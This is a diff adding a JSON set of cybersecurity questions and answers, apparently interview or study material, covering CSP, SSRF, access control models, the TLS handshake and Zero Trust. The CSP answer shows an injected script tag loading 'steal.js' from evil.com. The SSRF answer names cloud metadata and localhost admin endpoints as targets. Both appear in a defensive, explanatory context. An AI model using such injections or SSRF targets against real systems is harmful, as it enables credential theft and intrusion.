@@ -1,0 +1,63 @@
+[
+  {
+    "id": "cyber-11",
+    "question": "What is Content Security Policy (CSP), and how does it mitigate XSS and Data Injection attacks?",
+    "answer": "Content Security Policy (CSP) is an HTTP response header that allows site administrators to declare which dynamic resources are allowed to load and execute on their page. It is a powerful defense-in-depth mechanism against Cross-Site Scripting (XSS) and other code injection attacks.\n\n### How CSP Works\nBy default, browsers load and execute any script referenced in a page's source code, regardless of its origin. CSP allows you to specify a whitelist of trusted sources. If a script tries to load from a source not on the list, the browser blocks it.\n\n### Key Directives\n- `default-src`: Fallback for other directives.\n- `script-src`: Restricts the sources for JavaScript.\n- `style-src`: Restricts the sources for stylesheets.\n- `img-src`: Restricts the sources for images.\n- `connect-src`: Restricts the URLs to which the application can send requests (via XHR/Fetch).\n\n### CSP Mitigation Example\n\n```mermaid\nsequenceDiagram\n    autonumber\n    actor Victim\n    participant Browser\n    participant App as Web Application\n    participant Evil as Attacker Server\n\n    Victim->>Browser: Accesses page with injected script\n    Browser->>App: Request Page\n    App-->>Browser: Response with Header: Content-Security-Policy: script-src 'self' https://trusted.com\n    \n    Note over Browser: Browser parses HTML and finds injected script: <script src=\"http://evil.com/steal.js\"></script>\n    \n    alt Source is allowed\n        Note over Browser: Script from self or trusted.com executes\n    else Source is NOT allowed (evil.com)\n        Browser->>Browser: Block execution of steal.js\n        Browser-->>Victim: Console Error: CSP violation\n        Browser->>App: (Optional) Report violation via report-uri\n    end\n```\n\n### Common Pitfalls and Best Practices\n- **Avoid `unsafe-inline`**: Allowing inline scripts defeats much of the purpose of CSP as attackers can inject inline scripts easily.\n- **Avoid `unsafe-eval`**: Prevents the use of `eval()` and similar unsafe functions.\n- **Use Nonces or Hashes**: For necessary inline scripts, use a unique cryptographic nonce (number used once) for each request, or a hash of the script content.\n\n> [!IMPORTANT]\n> A strong CSP should start with `default-src 'none'` and then selectively enable only the resources actually needed by the application.",
+    "difficulty": "Hard",
+    "tags": [
+      "Web Security",
+      "CSP",
+      "XSS",
+      "Headers"
+    ]
+  },
+  {
+    "id": "cyber-12",
+    "question": "Explain Server-Side Request Forgery (SSRF) and how to prevent it.",
+    "answer": "Server-Side Request Forgery (SSRF) is a vulnerability where an attacker can abuse functionality on the server to read or update internal resources. The attacker can supply or modify a URL which the code running on the server will read or submit data to.\n\n### How SSRF Works\nIn a typical SSRF attack, the attacker might cause the server to make a connection to internal-only services within the organization's infrastructure. In other cases, they may force the server to connect to arbitrary external systems, potentially leaking sensitive data such as authorization credentials.\n\n### SSRF Attack Vector\n\n```mermaid\ngraph LR\n    Attacker[Attacker] -->|1. Request with target=http://localhost/admin| Server[Vulnerable Web Server]\n    Server -->|2. Internal Request| Internal[Internal Service / Metadata API]\n    Internal -->|3. Sensitive Data| Server\n    Server -->|4. Leaked Data| Attacker\n\n    style Server fill:#f9f,stroke:#333,stroke-width:2px\n    style Internal fill:#bbf,stroke:#333,stroke-width:2px\n```\n\n### High-Value Targets for SSRF\n- **Cloud Metadata Services**: (e.g., `http://169.254.169.254/`) often contain temporary credentials for the cloud environment.\n- **Internal Admin Panels**: Services not exposed to the public internet.\n- **Databases and File Shares**.\n\n### Prevention Strategies\n\n1. **Whitelist Permitted Domains**: If the application needs to fetch data from external URLs, maintain a strict whitelist of allowed domains.\n2. **Validate Input**: Ensure the URL schema is allowed (e.g., only `http` or `https`, disallowing `file://`, `gopher://`, etc.).\n3. **Disable HTTP Redirections**: Attackers often use redirects to bypass validation checks.\n4. **Network Segmentation**: Isolate the web server from sensitive internal services.\n\n> [!WARNING]\n> Relying on blacklists (like blocking `127.0.0.1` or `localhost`) is generally ineffective as attackers can use various encoding techniques or DNS rebinding to bypass them.",
+    "difficulty": "Hard",
+    "tags": [
+      "Web Security",
+      "SSRF",
+      "Cloud Security",
+      "OWASP Top 10"
+    ]
+  },
+  {
+    "id": "cyber-13",
+    "question": "Compare Role-Based Access Control (RBAC) and Attribute-Based Access Control (ABAC). When should you use which?",
+    "answer": "Both RBAC and ABAC are access control paradigms used to determine who has access to what resources in a system. They differ fundamentally in how they evaluate permissions.\n\n### Role-Based Access Control (RBAC)\nRBAC assigns permissions to specific roles (e.g., Administrator, Editor, Viewer), and users are assigned to those roles. Access is determined by the role the user holds.\n- **Pros**: Simple to understand, easy to manage for small to medium organizations.\n- **Cons**: Can lead to 'role explosion' in complex systems where roles become too granular.\n\n### Attribute-Based Access Control (ABAC)\nABAC evaluates access based on attributes of the subject (user), the resource, the action, and the environment (time, location). It uses boolean logic to grant or deny access.\n- **Pros**: Highly flexible, supports fine-grained access control, prevents role explosion.\n- **Cons**: Complex to design and implement, higher performance overhead for evaluation.\n\n### RBAC vs ABAC Decision Matrix\n\n```mermaid\ngraph TD\n    Start[Determine Access Control Needs] --> Scale{Organization Scale & Complexity}\n    Scale -->|Simple/Static| RBAC[Use RBAC]\n    Scale -->|Complex/Dynamic| ABAC[Use ABAC]\n\n    RBAC -->|Example| RoleDef[Role: 'Manager' can view 'Reports']\n    ABAC -->|Example| AttrDef[User with 'Department=HR' and 'Project=X' can view 'Doc' if 'Time is Business Hours']\n\n    style RBAC fill:#bbf,stroke:#333,stroke-width:2px\n    style ABAC fill:#f9f,stroke:#333,stroke-width:2px\n```\n\n### Comparison Table\n\n| Feature | RBAC | ABAC |\n| :--- | :--- | :--- |\n| **Basis of Access** | User Role | Attributes (User, Resource, Env) |\n| **Granularity** | Coarse-grained | Fine-grained |\n| **Complexity** | Low | High |\n| **Flexibility** | Limited | High |\n| **Auditing** | Easy (Check role assignments) | Complex (Must evaluate policies) |\n\n> [!TIP]\n> Many modern systems use a hybrid approach (sometimes called Role-centric ABAC) where roles are used as a primary attribute within an ABAC system to get the benefits of both.",
+    "difficulty": "Medium",
+    "tags": [
+      "Identity",
+      "Access Control",
+      "RBAC",
+      "ABAC",
+      "Security Architecture"
+    ]
+  },
+  {
+    "id": "cyber-14",
+    "question": "Describe the SSL/TLS Handshake process in detail.",
+    "answer": "The SSL/TLS handshake is the process by which a client and server establish the cryptographic keys and parameters needed for secure communication. It occurs before any application data (like HTTP) is transmitted.\n\n### Steps in a TLS 1.2 Handshake (Simplifed)\n\n1. **Client Hello**: The client sends its supported TLS versions, cipher suites, and a random string.\n2. **Server Hello**: The server responds with the chosen TLS version, cipher suite, its certificate, and another random string.\n3. **Authentication**: The client verifies the server's certificate with a trusted Certificate Authority (CA).\n4. **Key Exchange**: The client sends a 'pre-master secret' encrypted with the server's public key (or uses Diffie-Hellman for Perfect Forward Secrecy).\n5. **Session Keys**: Both parties generate the same symmetric session keys from the random strings and the pre-master secret.\n6. **Finished**: Both send encrypted messages indicating the handshake is complete.\n\n### TLS 1.2 Handshake Flow\n\n```mermaid\nsequenceDiagram\n    autonumber\n    participant Client\n    participant Server\n\n    Client->>Server: Client Hello (Supported Ciphers, Random A)\n    Server->>Client: Server Hello (Selected Cipher, Random B)\n    Server->>Client: Server Certificate\n    Note over Client: Client verifies certificate with CA\n    Client->>Server: Client Key Exchange (Pre-Master Secret encrypted with Server Pub Key)\n    Note over Client, Server: Both generate Symmetric Session Key\n    Client->>Server: Change Cipher Spec (Ready to encrypt)\n    Client->>Server: Finished\n    Server->>Client: Change Cipher Spec\n    Server->>Client: Finished\n    Note over Client, Server: Secure Session Established (Encrypted Data Flow)\n```\n\n### TLS 1.3 Improvements\nTLS 1.3 (the latest version) simplifies the process and improves performance by reducing the handshake to a single round trip (1-RTT) and removing obsolete, insecure cipher suites.\n\n> [!IMPORTANT]\n> Diffie-Hellman key exchange is preferred over RSA key exchange because it provides **Perfect Forward Secrecy (PFS)**. If the server's private key is compromised in the future, past recorded sessions cannot be decrypted.",
+    "difficulty": "Hard",
+    "tags": [
+      "Cryptography",
+      "Network Security",
+      "TLS/SSL",
+      "Web Security"
+    ]
+  },
+  {
+    "id": "cyber-15",
+    "question": "What are the core principles of Zero Trust Architecture (ZTA)?",
+    "answer": "Zero Trust is a security framework based on the principle of 'never trust, always verify.' It assumes that threats can exist both outside and inside the traditional network perimeter, and therefore, no user or device should be trusted by default.\n\n### Core Principles of Zero Trust\n\n1. **Verify Explicitly**: Always authenticate and authorize based on all available data points, including user identity, location, device health, service or workload, data classification, and anomalies.\n2. **Use Least Privilege Access**: Limit user access with Just-In-Time and Just-Enough-Access (JIT/JEA), risk-based adaptive polices, and data protection to protect both data and productivity.\n3. **Assume Breach**: Minimize the blast radius and segment access. Verify end-to-end encryption and use analytics to get visibility, drive detection, and improve defenses.\n\n### Zero Trust vs. Traditional Castle-and-Moat\n\n```mermaid\ngraph TD\n    subgraph Castle and Moat (Legacy)\n    Perimeter[Firewall / Perimeter] -->|Trusted| InternalNet[Internal Network]\n    InternalNet --> ResourceA[Sensitive Data]\n    InternalNet --> ResourceB[Servers]\n    External((Internet)) -->|Blocked| Perimeter\n    end\n\n    subgraph Zero Trust\n    User[User/Device] -->|Always Authenticate| Broker[Policy Decision Point]\n    Broker -->|Authorize Specific Access| Res1[App A]\n    Broker -->|Authorize Specific Access| Res2[App B]\n    Broker -->|Deny| Res3[App C]\n    end\n\n    style Perimeter fill:#f9f,stroke:#333,stroke-width:2px\n    style Broker fill:#bfb,stroke:#333,stroke-width:2px\n```\n\n### Key Components of a ZTA Implementation\n- **Micro-segmentation**: Breaking the network into small, isolated segments to contain breaches.\n- **Multi-Factor Authentication (MFA)**: Mandatory for all access.\n- **Continuous Monitoring**: Constantly analyzing behavior for signs of compromise.\n\n> [!NOTE]\n> Zero Trust is not a single product but a strategy and architecture. It often requires a combination of IAM, network security, and endpoint security tools working together.",
+    "difficulty": "Medium",
+    "tags": [
+      "Security Architecture",
+      "Zero Trust",
+      "Identity",
+      "Network Security"
+    ]
+  }
+]
